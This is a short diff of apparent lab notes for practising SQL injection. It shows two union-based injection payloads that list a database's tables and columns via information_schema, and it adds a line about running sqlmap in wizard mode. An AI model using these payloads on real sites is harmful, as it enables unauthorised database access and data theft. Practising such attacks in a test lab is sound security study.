@@ -30,3 +30,7 @@ To get the SQL server to have the proper databases for testing, youll need to cl
 ?id=-1' union select 1,group_concat(table_name),3 from information_schema.tables where table_schema=database() --+
 
 ?id=-1' union select 1,group_concat(column_name),3 from information_schema.columns where table_schema=database() --+
+
+sqlmap --wizard - launches sqlmap with command line prompts for options from the user. Need to specify url, difficulty, and verbosity. 
+
+
